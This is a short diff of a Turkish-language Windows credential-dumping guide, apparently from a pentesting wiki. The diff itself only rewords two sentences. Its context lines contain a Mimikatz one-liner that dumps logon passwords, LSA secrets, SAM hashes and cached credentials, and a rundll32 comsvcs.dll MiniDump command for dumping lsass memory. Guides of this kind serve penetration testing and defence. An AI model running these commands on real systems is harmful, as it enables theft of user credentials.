@@ -18,7 +18,7 @@ lsadump::sam
 mimikatz "privilege::debug" "token::elevate" "sekurlsa::logonpasswords" "lsadump::lsa /inject" "lsadump::sam" "lsadump::cache" "sekurlsa::ekeys" "exit"
 ```
 
-**Mimikatz'ın yapabildiği diğer şeyleri** [**bu sayfada**](credentials-mimikatz.md).
+**Mimikatz’in yapabileceği diğer şeyleri** [**bu sayfada**](credentials-mimikatz.md) bulabilirsiniz.
 
 ### Invoke-Mimikatz
 
@@ -94,7 +94,7 @@ Yürütme için aşağıdaki komut kullanılır:
 rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump <lsass pid> lsass.dmp full
 ```
 
-[**lssasy**](https://github.com/Hackndo/lsassy) ile **bu süreci otomatikleştirebilirsiniz**.
+**Bu süreci** [**lssasy**](https://github.com/Hackndo/lsassy) ile otomatikleştirebilirsiniz.
 
 ### <span class="translation-source-anchor" id="dumping-lsass-with-task-manager"></span>**Task Manager ile lsass dökümü alma**
 
